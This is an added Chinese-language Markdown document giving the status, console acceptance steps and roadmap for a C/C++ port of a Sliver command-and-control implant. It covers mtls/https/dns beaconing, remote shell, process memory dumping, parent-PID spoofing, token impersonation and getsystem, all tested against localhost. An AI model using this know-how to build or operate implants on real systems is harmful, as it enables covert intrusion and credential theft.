@@ -1,0 +1,242 @@
+# 现状清点、验收手册与后续规划（v0.15.x）
+
+本文是当前实现状态的单一入口：**功能清单 → 验收示例 → 模式矩阵 → 后续规划**。
+细则见 `25-handoff.md`（门禁与坑）、`27-roadmap-v015.md`（里程碑）、`28-p2-acceptance.md`（P2 实录）。
+
+---
+
+## 1. 总览
+
+| 维度 | 现状 |
+|---|---|
+| 代码规模 | 79 个 `.c/.h`，约 **19,372 行** |
+| 平台 | `src/platform/win32` 与 `src/platform/posix` 各 11 个模块（exec/fs/proc/net/thread/token/registry/services/screenshot/privs/dllload） |
+| 运行模式 | `session`（长连接调度）/ `beacon`（轮询）；编译期 `SLIVER_IS_BEACON` 决定，beacon 构建裁掉 `session.c` |
+| 传输 | `mtls`、`http`、`https`（TLS 不校验，同 Go 植入体）、`dns`（自定义 base64 + CRC32 ack）；`wg` 仅占位 |
+| 命令面 | `dispatch.c` 查表 **54 条**（见 §2） |
+| 产物裁剪 | 按注入配置 `features` 裁传输，实测 **−39,936 B**（807,424 → 767,488，mtls-only） |
+| 配置注入 | `config.json` → `implant_build_config.h`（mode/interval/jitter/poll/heartbeat/features） |
+| 心跳 | 默认 120 s，可由 `SLIVER_CPP_HEARTBEAT` 注入，运行期可 `reconfig` 改，夹在 [5 s, 1 h] |
+
+---
+
+## 2. 已实现功能点
+
+### 2.1 文件系统
+
+| 命令 | 消息 id | 说明 |
+|---|---|---|
+| `ls` / `pwd` / `cd` | 5 / 15 / 11 | |
+| `rm` / `mkdir` | 33 / 34 | |
+| `cp` / `mv` | 84…/ 异步 | 走异步通道 |
+| `chmod` / `chtimes` | 异步 | |
+| `upload` / `download` | 18 / 17 | 分块 |
+| `grep` | 129 | v2（含 preview） |
+| `chown` | 111 → 112 | **P2**：Windows 账号名→SID→`SetNamedSecurityInfo`；POSIX `getpwnam`/`getgrnam`；失败带 Win32/errno 码 |
+
+### 2.2 进程与执行
+
+| 命令 | 消息 id | 说明 |
+|---|---|---|
+| `ps` / `terminate` | 6 / 8 | ps 含 ppid |
+| `execute` | 44 | 异步 worker；`Env`/`EnvInheritance`/`Background`/`PPid` 均可解析 |
+| `execute -o`（`--ppid`） | 70 | **P2**：`ExecuteWindowsReq` → `PROC_THREAD_ATTRIBUTE_PARENT_PROCESS`（见 §4 注） |
+| `procdump` | 24 → 25 | **P2**：`MiniDumpNormal`，内联回传，客户端直接落盘 |
+| `execute-children` | 128 | |
+
+### 2.3 环境与服务
+
+| 命令 | 消息 id | 说明 |
+|---|---|---|
+| `env` | 14 | |
+| `env set` | 68 → 69 | **P2**：只改进程自身环境 |
+| `env unset` | 85 → 85 | **P2** |
+| `services` / `services info` | 52 / 53 | |
+| `services start` / `services stop` | 132 / 62 | start-by-name；**P2** 补 stop |
+| `services remove` | 63 → 63 | **P2**：客户端无该子命令，仅协议层 |
+
+### 2.4 系统信息与令牌
+
+| 命令 | 消息 id | 说明 |
+|---|---|---|
+| `ifconfig` / `netstat` / `mount` | 23 / 26 / 54 | |
+| `getprivs` / `whoami`(token owner) | 22 / 130 | |
+| `screenshot` | 48 | |
+| `make-token` / `rev2self` / `getsystem` | 55 / 57 / 56 | |
+
+### 2.5 注册表（Windows）
+
+`registry read/write/create-key/subkeys/values/delete-key` + `read-hive`：119/120/121/122/123/124/125。
+
+### 2.6 通道与会话控制
+
+| 命令 | 消息 id | 说明 |
+|---|---|---|
+| `shell` + 隧道数据/关闭/尺寸 | 12 / 21 / 22(close) / 23(resize) | beacon 侧有背压（不丢帧） |
+| `portfwd` | 19 | |
+| `kill`（KillSessionReq） | 4 | **P2**：1 s 后退出，不回包 |
+| `reconfig` | 83 → 84 | **P2**：运行期改 reconnect/interval/jitter/c2-uri（仅 beacon 开放） |
+
+### 2.7 明确不提供
+
+| 命令 | 原因 |
+|---|---|
+| `memfiles add/list/rm` | 参考实现是 Linux `memfd_create` + `/proc/<pid>/fd`；Windows 参考实现无 handler。三条请求改为返回明确错误，不再静默 |
+
+---
+
+## 3. 验收示例
+
+### 3.1 离线脚本（一条命令一行，`implant-cpp` 目录下）
+
+```powershell
+$env:GOPROXY='off'; $env:GOFLAGS='-mod=mod'
+
+# 单元测试（8 个）
+ctest --test-dir build/msvc-x64 -C Release
+
+# mtls：13 类 RPC + shell（400+ 帧）+ KillSessionReq（断言 "KILL ok"）
+tests\scripts\inject-config-selftest.ps1 -Port 9794
+tests\scripts\inject-config-selftest.ps1 -Port 9794 -Beacon
+tests\scripts\inject-config-selftest.ps1 -Port 9794 -Https
+tests\scripts\inject-config-selftest.ps1 -Port 9794 -Https -Beacon
+
+# http：会话 / 认证 POST / 编码器 / 大输出 shell / beacon / 背压
+tests\scripts\http-stub-selftest.ps1 -Port 9850
+tests\scripts\http-stub-selftest.ps1 -Port 9851 -ShellBurst
+tests\scripts\http-stub-selftest.ps1 -Port 9852 -Beacon
+tests\scripts\http-stub-selftest.ps1 -Port 9853 -BeaconShell
+
+# dns：INIT → 上传 → POLL → 任务结果；负例
+tests\scripts\dns-stub-selftest.ps1 -Port 15390
+tests\scripts\dns-stub-selftest.ps1 -Port 15391 -UnsignedBody
+
+# 体积预算
+tests\scripts\size-report.ps1 -MaxBytes 800000
+
+# 真 listener 全矩阵（mtls/http/dns × session/beacon 共 6 组）
+tests\scripts\live-listener-smoke.ps1 -All
+```
+
+### 3.2 服务端控制台验收（真实 server，逐条可复制）
+
+```text
+sliver > mtls --lport 34999
+sliver > generate-cpp --mtls 127.0.0.1:34999 --os windows --arch amd64 --format exe --debug --name accept
+（运行产物）
+
+sliver > sessions                 # 或 beacons
+sliver > use <ID>
+
+# —— 基础面 ——
+sliver > ls C:/
+sliver > ps                       # 含 Ppid 列
+sliver > execute --background -- cmd.exe /c "echo hi > C:/tmp/a.txt"
+sliver > download C:/tmp/a.txt
+sliver > shell                    # 交互 shell，退出后回到控制台
+
+# —— P2 wave 1 ——
+sliver > env set SLIVER_TEST hello
+sliver > env                      # 列表中出现 SLIVER_TEST=hello
+sliver > env unset SLIVER_TEST
+sliver > env                      # 已消失
+sliver > services                 # 列表
+sliver > services stop <name>     # 未提权返回 cannot stop the service
+
+# —— P2 wave 2 ——
+sliver > reconfig --beacon-interval 10s --beacon-jitter 2s     # 仅 beacon
+sliver > procdump -p <pid> -s D:/dump.mdmp                     # 落盘 MDMP
+sliver > kill                                                   # TUI 确认后植入体退出
+
+# —— P2 wave 3 ——
+sliver > chown D:/tmp/a.txt dell Users                          # 未提权 errno 5
+sliver > execute --ppid <pid> -- PING.EXE -n 40 127.0.0.1       # 见 §4 注
+sliver > memfiles add                                           # 明确报"不支持"
+```
+
+**控制台语法坑（全部实测过）**
+
+| 现象 | 正确做法 |
+|---|---|
+| `-o 1234` 被当成可执行路径（`win32 2`） | ppid 的 flag 是 **`--ppid`**；`-o` 是 `--output` |
+| `-NoProfile`/`-n 40` 被当成 exec 的 flag | 用 **`--`** 结束 flag 解析 |
+| 反斜杠路径在控制台被吃掉（`C:Windows...`） | 用 `/`（植入体会归一化）或裸文件名走 PATH |
+| `procdump -s D:\a\b.mdmp` 落盘成 `D:ab.mdmp` | `-s` 用 `/` 分隔 |
+| `kill` 无反应 | 它是 TUI 确认框，交互终端里按回车 |
+| `chown` 只给两个参数被拒 | 必须 `chown <path> <uid> <gid>` |
+
+---
+
+## 4. 模式矩阵（运行时验证）
+
+本轮（2026-11-28）全量实跑结果：
+
+| 组合 | 覆盖脚本 | 结果 |
+|---|---|---|
+| session × mtls | `inject-config-selftest.ps1`（含 KILL 断言） | ✅ PASS |
+| beacon × mtls | `inject-config-selftest.ps1 -Beacon` | ✅ PASS |
+| session × http | `live-listener-smoke -All` + `http-stub-selftest` | ✅ PASS |
+| beacon × http | `live-listener-smoke -All` + `http-stub-selftest -Beacon / -BeaconShell` | ✅ PASS（背压：261 帧、gaps=0、close_seq=261） |
+| session × https | `inject-config-selftest.ps1 -Https` | ⚠️ PASS 但**首连一次 age 交换失败**后重试成功（不稳定） |
+| beacon × https | `inject-config-selftest.ps1 -Https -Beacon` | ❌ **FAIL**（见下） |
+| session × dns | `live-listener-smoke -All` + `dns-stub-selftest` | ✅ PASS（负例：未签名回包被拒） |
+| beacon × dns | `live-listener-smoke -All` | ✅ PASS |
+
+**未通过项：beacon × https**
+
+```
+[warn ] http-c2: age key exchange failed (are the age secrets injected?)
+[warn ] beacon: register failed: http: session establish failed
+[warn ] beacon: connect failed: http: session establish failed        （此后每次重试都同样）
+```
+
+对端（stub）侧只有一行 `listening on 127.0.0.1:9794 (HTTPS C2, fixture certificate)`，
+**没有收到任何请求**；而 session × https 同一条链路能通（首次失败后重试成功）。
+结论：问题在植入体侧的 HTTPS 通道/TLS 客户端，不在服务端。三个待查点：
+1. beacon 每个周期新建 TLS 连接（session 复用同一连接），握手后首个请求未真正发出；
+2. `http_session.c` 在 https 下对空响应误判为 age 交换失败（错误信息误导）；
+3. TLS 客户端未处理 `close_notify`/重协商，第二次握手拿到的连接不可用。
+
+> **关于 `execute --ppid` 的证据等级**：wire/解码/传参三段已实测
+> （`rpc: type 70 → row 34`、`ppid=18200` 正确解码）。属性生效也有间接证据：
+> 指向可打开的父进程时子进程立刻 `0xC0000142`（`STATUS_DLL_INIT_FAILED`）。
+> 但"子进程父 pid == 伪造 pid 且存活"的干净证据尚未取得，卡点为：
+> 非提权会话对多数目标 `OpenProcess(PROCESS_CREATE_PROCESS)` 被拒（静默回退），
+> 以及能打开时子进程初始化失败（需要 `CREATE_BREAKAWAY_FROM_JOB` / 同 desktop 父进程）。
+
+---
+
+## 5. 后续规划
+
+### P0 缺陷（先修，0.5 天）
+
+| 项 | 现象与做法 |
+|---|---|
+| **beacon × https 不通** | 见 §4：对端收不到请求、session 侧首连也失败一次。做法：在 `http_session.c` 打出 TLS 握手结果与首包字节数，对比 session/beacon 两条路径；若确认是「每周期新建连接」，复用 session 的连接对象或显式 `SSL_shutdown` 后再连 |
+| 错误信息误导 | 「age key exchange failed」在「根本没收到响应」时也会打，改成区分 connect/TLS/HTTP/解密四段 |
+
+### P2 收尾（1~2 天）
+
+| 项 | 做法 | 验收 |
+|---|---|---|
+| PPID 干净证据 | spawn 时补 `CREATE_BREAKAWAY_FROM_JOB`；std 句柄 NUL 兜底；父进程优先选同 desktop | 子进程父 pid == `--ppid` 且存活 |
+| `memfiles` 决断 | 维持"明确不提供"，或在 Windows 用 delete-on-close 临时文件自定语义（需 operator 拍板） | 控制台报错/成功文案 |
+| 新命令进 harness | `setenv`/`chown`/`procdump` 加进 mtls 脚本断言 | `inject-config-selftest` 覆盖 |
+
+### P3 传输与网络（3~5 天）
+
+| 项 | 做法 |
+|---|---|
+| DNS 系统 resolver 发现 | 读 `GetAdaptersAddresses` / `/etc/resolv.conf`，替换 `dns://` URL 里的 parent |
+| 多 resolver 并发 | 同一 payload 并行查询，取首个响应，其余超时丢弃 |
+| WG 通道 | 完成 `channel_wg.c`（握手 + 会话复用），或明确从路线图移除 |
+
+### 质量与运维（持续）
+
+- 体积预算进 CI（`size-report.ps1 -MaxBytes`）；
+- 每个新命令必须同时进 `inject-config-selftest`（离线）与控制台验收（在线）；
+- 文档：本文 + `28-p2-acceptance.md` 保持"一条命令可复制"。
+
+---
+
+*本文件的矩阵结果由 `tests/scripts/*` 全量跑出，具体日志见各脚本输出。*
